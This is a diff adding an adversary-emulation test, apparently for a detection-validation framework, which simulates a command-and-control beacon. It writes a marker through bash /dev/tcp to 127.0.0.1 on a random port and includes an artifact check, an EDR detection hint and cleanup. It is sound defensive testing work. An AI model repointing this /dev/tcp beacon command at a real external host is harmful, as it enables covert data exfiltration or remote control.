@@ -1,0 +1,30 @@
+id: T1071.001
+name: C2 Beacon Pattern Simulation (Loopback Only)
+tactic: Command and Control
+platform: linux
+description: >
+  Real malware "beacons" -- makes small periodic outbound connections
+  to a C2 server. We simulate the NETWORK PATTERN of a beacon (a short
+  connection attempt with a small payload) but point it ONLY at
+  localhost on a throwaway port, so nothing ever leaves the machine.
+
+risk_note: >
+  Connects only to 127.0.0.1 on a random high port. No real external
+  network connection is ever made. If nothing is listening, the
+  connection simply fails closed -- which is the expected result.
+
+execution:
+  - "(echo '{{marker}}' | timeout 2 bash -c 'cat > /dev/tcp/127.0.0.1/{{rand_port}}' ) 2>/tmp/.vs_beacon_{{rand}}.log; echo done >> /tmp/.vs_beacon_{{rand}}.log"
+
+artifact_check:
+  command: "test -f /tmp/.vs_beacon_{{rand}}.log && echo EXISTS"
+  expect_in_output: "EXISTS"
+
+detection_hint: >
+  A network-aware EDR or host firewall log should record an outbound
+  TCP connection attempt from this process to a non-standard port.
+  Check your netflow/Sysmon-equivalent (auditd + network namespace
+  logging) for a short-lived connection matching this timestamp.
+
+cleanup:
+  - "rm -f /tmp/.vs_beacon_{{rand}}.log"
